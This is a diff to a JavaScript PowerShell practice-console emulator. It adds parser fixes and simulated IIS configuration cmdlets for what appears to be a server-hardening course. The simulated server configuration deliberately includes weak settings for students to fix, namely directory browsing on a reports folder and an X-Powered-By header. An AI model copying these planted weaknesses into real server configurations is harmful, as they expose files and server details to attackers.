@@ -10,6 +10,16 @@
 */
 (function (root) {
   'use strict';
+  // .NET patterns can start with inline options like (?i), (?s) or (?m). JavaScript wants them as flags.
+  var NativeRegExp = /x/.constructor;
+  var RegExp = function (p, f) {
+    if (typeof p === 'string') {
+      var m = /^\(\?([imsx]+)\)/.exec(p);
+      if (m) { p = p.slice(m[0].length); f = f || ''; m[1].split('').forEach(function (c) { if (c !== 'x' && f.indexOf(c) < 0) f += c; }); }
+    }
+    return new NativeRegExp(p, f);
+  };
+  RegExp.prototype = NativeRegExp.prototype;
 
   // ======================================================================
   //  Errors
@@ -93,7 +103,7 @@
       if (c === '@' && isIdStart(src[i + 1] || '')) { var spm = /^@([A-Za-z_][A-Za-z0-9_]*)/.exec(src.substring(i)); push('splat', spm[1]); i += spm[0].length; continue; }
       // type literal or index bracket
       if (c === '[') {
-        var tm = /^\[([A-Za-z][A-Za-z0-9_.]*(\[\])?)\]/.exec(src.substring(i));
+        var tm = /^\[([A-Za-z][A-Za-z0-9_.]*(?:\[\]|\[(?:\s*[A-Za-z][A-Za-z0-9_.]*(?:\[\])?\s*,?)+\](?:\[\])?)?)\]/.exec(src.substring(i));
         var prev = toks[toks.length - 1];
         var afterValue = prev && (prev.t === 'var' || prev.t === 'str' || prev.t === 'num' || (prev.t === 'p' && (prev.v === ')' || prev.v === ']')) || prev.t === 'word' && prev.member);
         if (tm && !afterValue) { push('type', tm[1]); i += tm[0].length; continue; }
@@ -495,7 +505,12 @@
   Parser.prototype.parsePipeElem = function () {
     var t = this.peek();
     if (t.t === 'word' && !t.member) return this.parseCommand();
-    if (t.t === 'p' && t.v === '&') { this.next(); return this.parseCommand(); }
+    if (t.t === 'p' && t.v === '&') {
+      this.next();
+      var nx = this.peek();
+      if (nx.t === 'var' || (nx.t === 'p' && nx.v === '(')) { var ce = this.parsePostfix(this.parsePrimary()); var cc = this.parseCommand({ t: 'word', v: '&' }); cc.callee = ce; return cc; }
+      return this.parseCommand();
+    }
     if (t.t === 'p' && (t.v === '%' || t.v === '?')) { this.next(); return this.parseCommand({ t: 'word', v: t.v === '%' ? 'ForEach-Object' : 'Where-Object' }); }
     return { t: 'expr', e: this.parseExpr() };
   };
@@ -657,10 +672,11 @@
       var k = this.next();
       var key = k.v;
       if (k.t === 'dash') key = '-' + k.v;
+      var kvar = k.t === 'var' ? k.v : null;
       this.expectP('=');
       this.skipNlOnly();
       var val = this.parseStatementValue();
-      pairs.push({ k: String(key), v: val });
+      pairs.push({ k: String(key), v: val, kvar: kvar });
       this.skipNl();
     }
     this.expectP('}');
@@ -793,6 +809,7 @@
     if (v.__type === 'FileHash') return 'Microsoft.Powershell.Utility.FileHash';
     if (v.__hash) return 'System.Collections.Hashtable';
     if (v.__type === 'Typelit') return v.Name;
+    if (v.__type === 'CimMethod') return v.Name;
     if (isObj(v)) {
       var keys = propKeys(v);
       return '@{' + keys.map(function (k) { return k + '=' + toStr(v[k]); }).join('; ') + '}';
@@ -835,7 +852,7 @@
   function newHash(ordered) { return { __hash: true, __ordered: !!ordered, __data: {}, __keys: {} }; }
 
   function wildToRe(p) {
-    var s = '^' + String(p).replace(/[.+^${}()|\\\[\]]/g, '\\$&').replace(/\*/g, '.*').replace(/\?/g, '.') + '$';
+    var s = '^' + String(p).replace(/[.+^${}()|\\\[\]]/g, '\\$&').replace(/\*/g, '[\\s\\S]*').replace(/\?/g, '[\\s\\S]') + '$';
     return new RegExp(s, 'i');
   }
   function cmpVals(a, b) {
@@ -1217,7 +1234,7 @@
       }
       case 'hash': {
         var h = newHash();
-        e.pairs.forEach(function (p) { var v = self.evalPipeValue(p.v); h.__data[p.k.toLowerCase()] = v; h.__keys[p.k.toLowerCase()] = p.k; });
+        e.pairs.forEach(function (p) { var v = self.evalPipeValue(p.v), key = p.kvar ? toStr(self.getVar(p.kvar)) : p.k; h.__data[key.toLowerCase()] = v; h.__keys[key.toLowerCase()] = key; });
         return h;
       }
       case 'sb': return { __type: 'ScriptBlock', body: e.body, __src: true };
@@ -1308,9 +1325,20 @@
       if (n === 'shouldprocess') {
         var tgt = toStr(args[0]), act = args.length > 1 ? toStr(args[1]) : o.MyInvocation;
         if (truthy(this.getVar('whatifpreference'))) { this.emitText('What if: Performing the operation "' + act + '" on target "' + tgt + '".', 'out'); return false; }
+        var rank = { none: 0, low: 1, medium: 2, high: 3 }, imp = rank[toStr(this.getVar('__confirmimpact') || 'Medium').toLowerCase()] || 2;
+        var pref = rank[toStr(this.getVar('confirmpreference') || 'High').toLowerCase()];
+        if (pref === undefined) pref = 3;
+        if (pref > 0 && imp >= pref) {
+          this.emitText('Confirm\nAre you sure you want to perform this action?\nPerforming the operation "' + act + '" on target "' + tgt + '".\n[Y] Yes  [A] Yes to All  [N] No  [L] No to All  [S] Suspend  [?] Help (default is "Y"):', 'out');
+          this.emitText('(Practice console: a real window waits for your answer here. Pretending you typed Y. Add -Confirm:$false to skip the question.)', 'note');
+        }
         return true;
       }
-      if (n === 'shouldcontinue') return true;
+      if (n === 'shouldcontinue') {
+        this.emitText(toStr(args[1] || 'Confirm') + '\n' + toStr(args[0]) + '\n[Y] Yes  [N] No  [S] Suspend  [?] Help (default is "Y"):', 'out');
+        this.emitText('(Practice console: a real window waits for your answer here. Pretending you typed Y.)', 'note');
+        return true;
+      }
       if (n === 'writeverbose') { if (/^continue$/i.test(toStr(this.getVar('verbosepreference')))) this.emitText('VERBOSE: ' + toStr(args[0]), 'warn'); return null; }
       if (n === 'throwterminatingerror') { var tte = new PSError(args[0] && args[0].__type === 'ErrorRecord' ? args[0].Exception.Message : toStr(args[0])); throw tte; }
     }
@@ -1331,7 +1359,12 @@
     if (typeof o === 'string') {
       var s = o;
       switch (n) {
-        case 'trim': return s.trim(); case 'trimstart': return s.replace(/^\s+/, ''); case 'trimend': return s.replace(/\s+$/, '');
+        case 'trim': case 'trimstart': case 'trimend': {
+          var chs = args.length ? args.map(toStr).join('') : null, cls = chs ? '[' + chs.replace(/[\]\\^-]/g, '\\$&') + ']' : '\\s';
+          if (n !== 'trimend') s = s.replace(new RegExp('^' + cls + '+'), '');
+          if (n !== 'trimstart') s = s.replace(new RegExp(cls + '+$'), '');
+          return s;
+        }
         case 'toupper': return s.toUpperCase(); case 'tolower': return s.toLowerCase();
         case 'contains': return s.indexOf(toStr(args[0])) >= 0;
         case 'startswith': return s.indexOf(toStr(args[0])) === 0;
@@ -1417,7 +1450,7 @@
       case 'replace': {
         var r2 = toStr(this.evalExpr(e.r2)), re2;
         try { re2 = new RegExp(toStr(r), 'gi'); } catch (ex2) { throw new PSError('That regular expression pattern is not valid: ' + toStr(r)); }
-        var rep = r2.replace(/\$(\d)/g, '$$$1');
+        var rep = r2.replace(/\$\{(\w+)\}/g, function (m0, g) { return /^\d+$/.test(g) ? '$' + g : '$<' + g + '>'; }).replace(/\$0/g, '$&');
         var f = function (x) { return toStr(x).replace(re2, rep); };
         return isArr(l) ? l.map(f) : f(l);
       }
@@ -1461,6 +1494,7 @@
         if (s.op !== '=') {
           var cur = this.evalExpr(tg);
           val = this.evalBin({ t: 'bin', op: s.op === '+=' ? '+' : '-', l: { t: 'lit', v: cur }, r: { t: 'lit', v: val } });
+          if (s.op === '+=' && isArr(cur) && this.simCost) this.simCost(cur.length * 0.00005 + 0.002);
         }
         if (tg.t === 'var') this.setVar(tg.name, val);
         else if (tg.t === 'member') setProp(this.evalExpr(tg.o), tg.dyn ? toStr(this.getVar(tg.dyn)) : tg.name, val);
@@ -1517,17 +1551,22 @@
             else {
               var pv = this.evalExpr(cl.pat);
               if (s.flags.wildcard) ok = wildToRe(toStr(pv)).test(toStr(item));
-              else if (s.flags.regex) { try { ok = new RegExp(toStr(pv), s.flags.casesensitive ? '' : 'i').test(toStr(item)); } catch (rx) { throw new PSError('That regular expression pattern is not valid: ' + toStr(pv)); } }
+              else if (s.flags.regex) {
+                var sm;
+                try { sm = new RegExp(toStr(pv), s.flags.casesensitive ? '' : 'i').exec(toStr(item)); } catch (rx) { throw new PSError('That regular expression pattern is not valid: ' + toStr(pv)); }
+                ok = !!sm;
+                if (sm) { var smh = newHash(); sm.forEach(function (g, gi) { if (g !== undefined) { smh.__data[String(gi)] = g; smh.__keys[String(gi)] = String(gi); } }); if (sm.groups) Object.keys(sm.groups).forEach(function (gn) { if (sm.groups[gn] !== undefined) { smh.__data[gn.toLowerCase()] = sm.groups[gn]; smh.__keys[gn.toLowerCase()] = gn; } }); this.vars['matches'] = smh; }
+              }
               else ok = eqVals(item, pv, s.flags.casesensitive);
             }
             if (ok) {
               matched = true;
               try { outS = outS.concat(this.runBlockWith({ body: cl.body }, item)); }
-              catch (sx) { if (sx instanceof BreakSignal) { stop = true; skipRest = true; } else if (sx instanceof ContinueSignal) { skipRest = true; } else throw sx; }
+              catch (sx) { if (sx instanceof BreakSignal) { outS = outS.concat(sx.partial || []); stop = true; skipRest = true; } else if (sx instanceof ContinueSignal) { outS = outS.concat(sx.partial || []); skipRest = true; } else throw sx; }
             }
           }
           if (!matched && s.def && !stop) {
-            try { outS = outS.concat(this.runBlockWith({ body: s.def }, item)); } catch (dx) { if (dx instanceof BreakSignal) stop = true; else if (!(dx instanceof ContinueSignal)) throw dx; }
+            try { outS = outS.concat(this.runBlockWith({ body: s.def }, item)); } catch (dx) { if (dx instanceof BreakSignal || dx instanceof ContinueSignal) outS = outS.concat(dx.partial || []); if (dx instanceof BreakSignal) stop = true; else if (!(dx instanceof ContinueSignal)) throw dx; }
           }
         }
         return outS;
@@ -1551,6 +1590,7 @@
       }
       case 'throw': {
         var tvv = s.value ? unwrap(this.execPipeline(s.value)) : null;
+        if (!s.value) { var curErr = this.getVar('_'); if (curErr && curErr.__type === 'ErrorRecord') tvv = curErr; }
         var tmsg = tvv && tvv.__type === 'ErrorRecord' ? tvv.Exception.Message : (tvv === null ? 'ScriptHalted' : toStr(tvv));
         var te = new PSError(tmsg); te.thrown = true;
         if (tvv && tvv.__type === 'ErrorRecord') te.recorded = tvv;
@@ -2039,6 +2079,7 @@
     needInput(input, 'Group-Object');
     var propV = b.get('Property', 0), prop = toStr(propV), groups = {}, order = [];
     input.forEach(function (o) { var k = propV === undefined || (!isObj(o) && !isArr(o)) && propV === undefined ? toStr(o) : (propV && propV.__type === 'ScriptBlock' ? toStr(unwrap(this.runBlockWith(propV, o))) : (isArr(propV) ? propV.map(function (pp) { return pp && pp.__type === 'ScriptBlock' ? toStr(unwrap(this.runBlockWith(pp, o))) : toStr(getProp(o, toStr(pp))); }, this).join(', ') : toStr(getProp(o, prop)))); if (!groups[k.toLowerCase()]) { groups[k.toLowerCase()] = { __type: 'GroupInfo', Count: 0, Name: k, Group: [] }; order.push(k.toLowerCase()); } groups[k.toLowerCase()].Count++; groups[k.toLowerCase()].Group.push(o); }, this);
+    if (b.sw('NoElement')) return order.map(function (k) { return { __type: 'GroupInfoNoElement', Count: groups[k].Count, Name: groups[k].Name, __selected: ['Count', 'Name'] }; });
     return order.map(function (k) { return groups[k]; });
   });
   def('Format-Table', 'Formats the output as a table.', function (b, input) {
@@ -2339,7 +2380,7 @@
     var boot = new Date(); boot.setDate(boot.getDate() - 4); boot.setHours(6, 12, 30, 0);
     if (cls === 'win32_operatingsystem') return { __type: 'OS', SystemDirectory: 'C:\\Windows\\system32', Organization: '', BuildNumber: '20348', RegisteredUser: 'Lab Admin', SerialNumber: '00454-60000-00001-AA000', Version: '10.0.20348', Caption: 'Microsoft Windows Server 2022 Standard', LastBootUpTime: boot, TotalVisibleMemorySize: 8388148, FreePhysicalMemory: 3912004, CSName: COMPUTER, OSArchitecture: '64-bit' };
     if (cls === 'win32_logicaldisk') return { __type: 'Disk', DeviceID: 'C:', DriveType: 3, ProviderName: '', VolumeName: '', Size: 106847793152, FreeSpace: 44766584832 };
-    if (cls === 'win32_computersystem') return { __type: 'PSCustomObject', Name: COMPUTER, Domain: 'lab.local', Manufacturer: 'Microsoft Corporation', Model: 'Virtual Machine', TotalPhysicalMemory: 8589463552, NumberOfProcessors: 1 };
+    if (cls === 'win32_computersystem') return { __type: 'PSCustomObject', Name: COMPUTER, Domain: 'lab.local', Manufacturer: 'Microsoft Corporation', Model: 'Virtual Machine', TotalPhysicalMemory: 8589463552, NumberOfProcessors: 1, NumberOfLogicalProcessors: 2 };
     if (cls === 'win32_bios') return { __type: 'PSCustomObject', SMBIOSBIOSVersion: 'Hyper-V UEFI Release v4.1', Manufacturer: 'Microsoft Corporation', SerialNumber: '0000-0000-0000-0000' };
     throw new PSError('The practice console knows Win32_OperatingSystem, Win32_LogicalDisk, Win32_ComputerSystem and Win32_BIOS. Try ' + cls + ' on your lab machine.', 'unsupported');
   });
@@ -3342,6 +3383,8 @@
     if (common.Verbose !== undefined) scope['verbosepreference'] = truthy(common.Verbose) ? 'Continue' : 'SilentlyContinue';
     if (common.Debug !== undefined && truthy(common.Debug)) scope['debugpreference'] = 'Continue';
     if (common.WhatIf !== undefined) scope['whatifpreference'] = truthy(common.WhatIf);
+    scope['__confirmimpact'] = cb ? toStr(this.attrVal(cb, 'confirmimpact') || 'Medium') : 'Medium';
+    if (common.Confirm !== undefined) scope['confirmpreference'] = truthy(common.Confirm) ? 'Low' : 'None';
     if (common.ErrorAction !== undefined) scope['erroractionpreference'] = toStr(common.ErrorAction);
     if (common.ErrorVariable !== undefined) { this.rootVars[toStr(common.ErrorVariable).replace(/^\+/, '').toLowerCase()] = []; }
     var psb = newHash();
@@ -4325,11 +4368,21 @@
   COMMANDS['get-module'].impl = function (b, input, ctx) {
     var res = _getModule.call(this, b, input, ctx);
     if (b.sw('ListAvailable')) {
-      var self = this, extra = [];
+      var self = this, groups = [];
       this.modulePaths().slice(0, 2).forEach(function (mp) {
-        Object.keys(self.fs).forEach(function (k) { var nd = self.fs[k]; if (nd.type === 'file' && k.indexOf(mp.toLowerCase() + '\\') === 0 && /\.ps[dm]1$/.test(k) && !(/\.psm1$/.test(k) && self.fs[k.replace(/\.psm1$/, '.psd1')])) { var parts = nd.path.substr(mp.length + 1).split('\\'); if (parts.length === 2 && parts[1].replace(/\.ps[dm]1$/i, '').toLowerCase() === parts[0].toLowerCase() && !extra.some(function (e) { return e.Name === parts[0]; })) extra.push({ __type: 'PSModuleInfo', ModuleType: 'Script', Version: /\.psd1$/i.test(k) ? toStr(psd1Value(nd.content, 'ModuleVersion') || '0.0') : '0.0', Name: parts[0], ExportedCommands: '' }); } });
+        var extra = [];
+        Object.keys(self.fs).sort().forEach(function (k) {
+          var nd = self.fs[k];
+          if (nd.type !== 'file' || k.indexOf(mp.toLowerCase() + '\\') !== 0 || !/\.ps[dm]1$/.test(k) || (/\.psm1$/.test(k) && self.fs[k.replace(/\.psm1$/, '.psd1')])) return;
+          var parts = nd.path.substr(mp.length + 1).split('\\'), name = parts[0], leaf = parts[parts.length - 1].replace(/\.ps[dm]1$/i, '');
+          var ok = (parts.length === 2 || (parts.length === 3 && /^\d+(\.\d+)+$/.test(parts[1]))) && leaf.toLowerCase() === name.toLowerCase();
+          if (!ok) return;
+          var ver = /\.psd1$/i.test(k) ? toStr(psd1Value(nd.content, 'ModuleVersion') || '0.0') : (parts.length === 3 ? parts[1] : '0.0');
+          if (!extra.some(function (e) { return e.Name === name && e.Version === ver; })) extra.push({ __type: 'PSModuleInfo', ModuleType: 'Script', Version: ver, Name: name, ExportedCommands: '' });
+        });
+        if (extra.length) groups = groups.concat([{ __formatted: true, lines: ['', '', '    Directory: ' + mp, ''] }]).concat(extra);
       });
-      if (extra.length) res = [{ __formatted: true, lines: ['', '', '    Directory: ' + this.modulePaths()[0], ''] }].concat(extra).concat(res);
+      if (groups.length) res = groups.concat(res);
     }
     return res;
   };
@@ -6178,7 +6231,8 @@
       '        <bindings>', '          <binding protocol="http" bindingInformation="*:8080:" />'].concat(withHttps ? ['          <binding protocol="https" bindingInformation="*:443:' + host + '" sslFlags="1" />'] : []).concat([
       '        </bindings>', '      </site>', '      <siteDefaults>', '        <logFile logFormat="W3C" directory="%SystemDrive%\\inetpub\\logs\\LogFiles" localTimeRollover="false" />', '      </siteDefaults>', '    </sites>',
       '  </system.applicationHost>', '  <system.webServer>', '    <directoryBrowse enabled="false" />', '    <httpErrors errorMode="DetailedLocalOnly" />',
-      '    <security>', '      <requestFiltering>', '        <requestLimits maxAllowedContentLength="30000000" />', '      </requestFiltering>', '    </security>', '  </system.webServer>',
+      '    <httpProtocol>', '      <customHeaders>', '        <add name="X-Powered-By" value="ASP.NET" />', '      </customHeaders>', '    </httpProtocol>',
+      '    <security>', '      <authentication>', '        <anonymousAuthentication enabled="true" userName="IUSR" />', '        <windowsAuthentication enabled="false" />', '        <basicAuthentication enabled="false" />', '      </authentication>', '      <requestFiltering>', '        <requestLimits maxAllowedContentLength="30000000" />', '      </requestFiltering>', '    </security>', '  </system.webServer>',
       '  <location path="LabApp/reports">', '    <system.webServer>', '      <directoryBrowse enabled="true" />', '    </system.webServer>', '  </location>',
       '</configuration>']).join('\r\n') + '\r\n';
   }
@@ -6330,6 +6384,1597 @@
     if (host === '10.10.20.31') { c.get = function (n, i) { if (String(n).toLowerCase() === 'serverinstance') return 'LAB-SQL01'; return b.get(n, i); }; return _sqlcmdSQ.call(this, c, input, ctx); }
     return _sqlcmdSQ.call(this, b, input, ctx);
   };
+
+
+  // =====================================================================
+  //  IIS administration, Days 6 to 10: configuration through the
+  //  WebAdministration cmdlets, authentication and SPNs, hardening,
+  //  URL Rewrite, deployment and busier logs.
+  // =====================================================================
+  var I3_DEFAULTS = {
+    'system.webserver/security/authentication/anonymousauthentication': { enabled: 'True', username: 'IUSR' },
+    'system.webserver/security/authentication/windowsauthentication': { enabled: 'False', useAppPoolCredentials: 'False', useKernelMode: 'True' },
+    'system.webserver/security/authentication/basicauthentication': { enabled: 'False' },
+    'system.webserver/directorybrowse': { enabled: 'False', showFlags: 'Date, Time, Size, Extension' },
+    'system.webserver/security/requestfiltering': { removeServerHeader: 'False', allowDoubleEscaping: 'False', allowHighBitCharacters: 'True' },
+    'system.webserver/security/requestfiltering/requestlimits': { maxAllowedContentLength: '30000000', maxUrl: '4096', maxQueryString: '2048' },
+    'system.webserver/httperrors': { errorMode: 'DetailedLocalOnly' },
+    'system.applicationhost/sites/sitedefaults/logfile': { logFormat: 'W3C', localTimeRollover: 'False', period: 'Daily', directory: '%SystemDrive%\\inetpub\\logs\\LogFiles',
+      logExtFileFlags: 'Date, Time, ClientIP, UserName, ServerIP, Method, UriStem, UriQuery, HttpStatus, Win32Status, TimeTaken, ServerPort, UserAgent, Referer, HttpSubStatus' }
+  };
+  var I3_ITEM = { customheaders: 'add', rules: 'rule', authorization: 'add', fileextensions: 'add', hiddensegments: 'add', files: 'add' };
+  var I3_LOCKED = /^system\.webserver\/security\/authentication\//;
+  function i3Steps(filter) {
+    return String(filter).replace(/^\/+/, '').split('/').filter(Boolean).map(function (s) {
+      var m = /^([\w.-]+)(?:\[@([\w.-]+)\s*=\s*['"]([^'"]*)['"]\])?$/.exec(s.trim());
+      if (!m) throw new PSError("The filter '" + filter + "' isn't valid. Use a path like system.webServer/directoryBrowse.");
+      return { name: m[1], key: m[2] || null, val: m[3] || null };
+    });
+  }
+  function i3Kid(el, step, create) {
+    var k = (el.__kids || []).filter(function (c) {
+      if (c.__name.toLowerCase() !== step.name.toLowerCase()) return false;
+      if (!step.key) return true;
+      return c.__attrs.some(function (a) { return a[0].toLowerCase() === step.key.toLowerCase() && a[1] === step.val; });
+    })[0];
+    if (!k && create) { k = xmlNode(step.name, el.__doc ? null : el); k.__ownerDoc = el.__doc ? el : el.__ownerDoc; if (step.key) k.__attrs.push([step.key, step.val]); el.__kids.push(k); }
+    return k || null;
+  }
+  function i3Attr(el, name) { var a = el && el.__attrs.filter(function (x) { return x[0].toLowerCase() === name.toLowerCase(); })[0]; return a ? a[1] : undefined; }
+  function i3SetAttr(el, name, val) { var a = el.__attrs.filter(function (x) { return x[0].toLowerCase() === name.toLowerCase(); })[0]; if (a) a[1] = val; else el.__attrs.push([name, val]); }
+  function i3Root(h) { return h === COMPUTER ? 'C:' : '\\\\' + h + '\\C$'; }
+  var I3_APPHOST = '\\Windows\\System32\\inetsrv\\config\\applicationHost.config';
+  // Where a -PSPath / -Location pair points: the server's applicationHost.config
+  // (with a <location> tag) or a web.config in the site's folder.
+  function i3Target(session, b) {
+    var ps = toStr(b.get('PSPath') || 'MACHINE/WEBROOT/APPHOST'), loc = b.has('Location') ? toStr(b.get('Location')) : '', h = curHost(session);
+    var m = /^IIS:\\+Sites\\+([^\\]+)(\\(.*))?$/i.exec(ps);
+    if (m) {
+      var site = m[1], sub = (m[3] || '').replace(/\\+$/, '');
+      if (!/^labapp$/i.test(site) && !/^default web site$/i.test(site)) throw new PSError("Cannot find path '" + ps + "' because it does not exist.");
+      var folder = /^labapp$/i.test(site) ? '\\inetpub\\LabApp' : '\\inetpub\\wwwroot';
+      return { kind: 'web', host: h, file: i3Root(h) + folder + (sub ? '\\' + sub : '') + '\\web.config', loc: (/^labapp$/i.test(site) ? 'LabApp' : 'Default Web Site') + (sub ? '/' + sub.replace(/\\/g, '/') : ''), ps: ps };
+    }
+    if (!/^(MACHINE\/WEBROOT\/APPHOST|IIS:\\*)$/i.test(ps)) throw new PSError("Cannot find path '" + ps + "' because it does not exist.");
+    return { kind: 'apphost', host: h, file: i3Root(h) + I3_APPHOST, loc: loc.replace(/^\/+|\/+$/g, ''), ps: ps };
+  }
+  function i3Load(session, file, create) {
+    var n = session.fs[file.toLowerCase()];
+    if (!n) { if (!create) return null; return parseXml('<?xml version="1.0" encoding="UTF-8"?>\r\n<configuration>\r\n</configuration>'); }
+    try { return parseXml(n.content); } catch (e) {
+      throw new PSError('Filename: \\\\?\\' + file.replace(/^\\\\[^\\]+\\C\$/i, 'C:') + '\r\nError: Configuration file is not well-formed XML');
+    }
+  }
+  function i3Save(session, file, doc) {
+    var had = session.fs[file.toLowerCase()], comment = had && /<!--[^]*?-->/.exec(had.content);
+    var text = xmlOuter(doc, true, 0).replace(/\n/g, '\r\n') + '\r\n';
+    if (comment && text.indexOf(comment[0]) < 0) text = text.replace(/(\?>\r\n)/, '$1' + comment[0] + '\r\n');
+    if (!session.fs[session.parentOf(file).toLowerCase()]) throw new PSError("Could not find a part of the path '" + file + "'.");
+    session.writeFile(file, text);
+  }
+  // The element a filter names in one scope (root, a <location>, or a web.config).
+  function i3ScopeEl(doc, loc, steps, create, kind) {
+    var conf = i3Kid(doc, { name: 'configuration' }, create);
+    if (!conf) return null;
+    var base = conf;
+    if (kind === 'apphost' && loc) {
+      base = conf.__kids.filter(function (c) { return c.__name === 'location' && (i3Attr(c, 'path') || '').toLowerCase() === loc.toLowerCase(); })[0];
+      if (!base && create) { base = xmlNode('location', conf); base.__ownerDoc = doc; base.__attrs.push(['path', loc]); conf.__kids.push(base); }
+      if (!base) return null;
+    }
+    var el = base;
+    for (var i = 0; i < steps.length && el; i++) el = i3Kid(el, steps[i], create);
+    return el;
+  }
+  // Every scope that applies to a location, least specific first.
+  function i3Scopes(session, h, loc) {
+    var out = [], ah = i3Load(session, i3Root(h) + I3_APPHOST);
+    if (ah) out.push({ doc: ah, kind: 'apphost', loc: '' });
+    var parts = loc ? loc.split('/') : [];
+    for (var i = 1; i <= parts.length; i++) {
+      var l = parts.slice(0, i).join('/');
+      if (ah) out.push({ doc: ah, kind: 'apphost', loc: l });
+      if (/^labapp$/i.test(parts[0]) || /^default web site$/i.test(parts[0])) {
+        var folder = /^labapp$/i.test(parts[0]) ? '\\inetpub\\LabApp' : '\\inetpub\\wwwroot';
+        var wc = i3Root(h) + folder + (i > 1 ? '\\' + parts.slice(1, i).join('\\') : '') + '\\web.config';
+        var d = i3Load(session, wc);
+        if (d) out.push({ doc: d, kind: 'web', loc: l, file: wc });
+      }
+    }
+    return out;
+  }
+  function i3Effective(session, h, loc, filter, attr) {
+    var steps = i3Steps(filter), val, from = 'default';
+    i3Scopes(session, h, loc).forEach(function (s) {
+      var el = i3ScopeEl(s.doc, s.loc, steps, false, s.kind), v = i3Attr(el, attr);
+      if (v !== undefined) { val = v; from = s.kind === 'web' ? s.file : (s.loc ? 'location ' + s.loc : 'server'); }
+    });
+    if (val === undefined) { var d = I3_DEFAULTS[filter.replace(/^\/+/, '').toLowerCase()] || {}; var dk = Object.keys(d).filter(function (k) { return k.toLowerCase() === attr.toLowerCase(); })[0]; val = dk ? d[dk] : null; }
+    return { value: val, from: from };
+  }
+  function i3Collection(session, h, loc, filter) {
+    var steps = i3Steps(filter), items = [];
+    var item = I3_ITEM[steps[steps.length - 1].name.toLowerCase()] || 'add';
+    i3Scopes(session, h, loc).forEach(function (s) {
+      var el = i3ScopeEl(s.doc, s.loc, steps, false, s.kind);
+      if (!el) return;
+      el.__kids.forEach(function (c) {
+        var nm = c.__name.toLowerCase();
+        if (nm === 'clear') items = [];
+        else if (nm === 'remove') { var key = i3Attr(c, 'name'); items = items.filter(function (x) { return i3Attr(x, 'name') !== key; }); }
+        else if (nm === item) { var key2 = i3Attr(c, 'name'); items = items.filter(function (x) { return key2 === undefined || i3Attr(x, 'name') !== key2; }); items.push(c); }
+      });
+    });
+    return items;
+  }
+  function i3Bool(v) { return /^true$/i.test(String(v)) ? 'True' : /^false$/i.test(String(v)) ? 'False' : String(v); }
+  function i3Value(v) {
+    if (v === null || v === undefined) return null;
+    if (/^(true|false)$/i.test(String(v))) return /^true$/i.test(String(v));
+    if (/^\d+$/.test(String(v))) return Number(v);
+    return v;
+  }
+  function i3ElemObj(el) { var o = { __type: 'ConfigurationElement' }; el.__attrs.forEach(function (a) { o[a[0]] = i3Value(a[1]); }); return o; }
+  function i3Loc(t) { return t.loc; }
+  def('Get-WebConfigurationProperty', 'Reads an IIS setting: give the -Filter (the section), the -Name (the setting) and where (-PSPath and -Location).', function (b) {
+    var t = i3Target(this, b), filter = toStr(b.get('Filter')), name = toStr(b.get('Name') || '.');
+    if (!b.has('Filter')) throw new PSError('Get-WebConfigurationProperty needs -Filter, like: -Filter system.webServer/directoryBrowse -Name enabled');
+    if (t.kind === 'web') i3Load(this, t.file); // a broken web.config fails here, as in IIS
+    if (name === '.' || /^collection$/i.test(name)) return i3Collection(this, t.host, i3Loc(t), filter).map(i3ElemObj);
+    var e = i3Effective(this, t.host, i3Loc(t), filter, name);
+    if (e.value === null) throw new PSError("Get-WebConfigurationProperty : Property " + name + " is not found on " + filter.replace(/^\/+/, '') + '.');
+    return { __type: 'ConfigurationAttribute', Name: name, Value: i3Value(e.value), IsInheritedFromDefaultValue: e.from === 'default', IsProtected: false, TypeName: /^(true|false)$/i.test(e.value) ? 'System.Boolean' : /^\d+$/.test(e.value) ? 'System.Int64' : 'System.String' };
+  });
+  DEFAULT_PROPS.ConfigurationAttribute = ['Name', 'Value', 'IsInheritedFromDefaultValue'];
+  function i3Write(session, b, verb, fn) {
+    var t = i3Target(session, b), filter = toStr(b.get('Filter') || ''), clean = filter.replace(/^\/+/, '').toLowerCase();
+    if (!filter) throw new PSError(verb + '-WebConfigurationProperty needs -Filter, like: -Filter system.webServer/directoryBrowse');
+    if (t.kind === 'web' && I3_LOCKED.test(clean)) throw new PSError(verb + '-WebConfigurationProperty : This configuration section cannot be used at this path. This happens when the section is locked at a parent level. Locking is either by default (overrideModeDefault="Deny"), or set explicitly by a location tag with overrideMode="Deny" or the legacy allowOverride="false". (Authentication is locked at the server: use -PSPath MACHINE/WEBROOT/APPHOST -Location \'' + t.loc + '\'.)');
+    if (t.kind === 'web' && /^system\.applicationhost/.test(clean)) throw new PSError(verb + '-WebConfigurationProperty : ' + filter + ' can only be set in applicationHost.config. Use -PSPath MACHINE/WEBROOT/APPHOST.');
+    var where = t.kind === 'web' ? t.file.replace(/^\\\\([^\\]+)\\C\$/i, '\\\\$1\\C$') : (t.loc ? 'applicationHost.config, location ' + t.loc : 'applicationHost.config');
+    if (b.sw('WhatIf')) { session.emitText('What if: Performing the operation "' + verb + ' Configuration Property" on target "' + filter + ' (' + where + ')".'); return []; }
+    var doc = i3Load(session, t.file, true), steps = i3Steps(filter);
+    fn(doc, steps, t);
+    i3Save(session, t.file, doc);
+    return [];
+  }
+  function i3HashPairs(v) {
+    if (!v || !v.__hash) return null;
+    return Object.keys(v.__data).map(function (k) { return [v.__keys[k], toStr(v.__data[k])]; });
+  }
+  def('Set-WebConfigurationProperty', 'Changes an IIS setting: -Filter (the section), -Name (the setting), -Value, and where (-PSPath and -Location).', function (b) {
+    var name = toStr(b.get('Name') || ''), val = b.get('Value');
+    if (!name) throw new PSError('Set-WebConfigurationProperty needs -Name and -Value, like: -Name enabled -Value False');
+    return i3Write(this, b, 'Set', function (doc, steps, t) {
+      var el = i3ScopeEl(doc, t.kind === 'apphost' ? t.loc : '', steps, true, t.kind);
+      var pairs = i3HashPairs(val);
+      if (pairs && (name === '.' || /^collection$/i.test(name))) { pairs.forEach(function (p) { i3SetAttr(el, p[0], p[1]); }); return; }
+      i3SetAttr(el, name, typeof val === 'boolean' ? (val ? 'true' : 'false') : (/^(true|false)$/i.test(toStr(val)) ? toStr(val).toLowerCase() : toStr(val)));
+    });
+  });
+  def('Add-WebConfigurationProperty', 'Adds an item to an IIS collection, such as a custom header or a rewrite rule.', function (b) {
+    var val = b.get('Value'), pairs = i3HashPairs(val);
+    if (!pairs) throw new PSError('Add-WebConfigurationProperty needs -Name . and a -Value hashtable, like: -Value @{ name = \'X-Frame-Options\'; value = \'SAMEORIGIN\' }');
+    return i3Write(this, b, 'Add', function (doc, steps, t) {
+      var el = i3ScopeEl(doc, t.kind === 'apphost' ? t.loc : '', steps, true, t.kind), item = xmlNode(I3_ITEM[steps[steps.length - 1].name.toLowerCase()] || 'add', el);
